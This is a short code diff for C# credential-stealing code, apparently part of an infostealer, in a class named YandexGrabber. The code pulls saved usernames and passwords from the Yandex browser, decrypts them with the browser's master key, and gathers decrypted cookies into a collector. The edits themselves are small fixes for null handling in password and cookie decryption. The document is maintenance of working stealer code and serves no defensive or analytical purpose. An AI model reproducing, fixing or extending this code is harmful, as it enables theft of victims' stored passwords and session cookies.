@@ -122,7 +122,7 @@ public static class YandexGrabber
                     string url = reader.GetString(0);
                     string username = reader.GetString(1);
                     byte[] encrypted = (byte[])reader.GetValue(2);
-                    string password = BrowserGrabberCore.DecryptValue(encrypted, masterKey);
+                    string? password = BrowserGrabberCore.DecryptValue(encrypted, masterKey);
                     Collector.YandexLoginData.Add(new YandexLoginData(url, username, password));
                 }
                 catch { }
@@ -349,6 +349,9 @@ public static class YandexGrabber
                         continue;
 
                     plain = StripCookieHash(plain, domain);
+
+                    if (plain == null)
+                        continue;
 
                     string value = Encoding.UTF8.GetString(plain);
                     string path = reader.GetString(3);
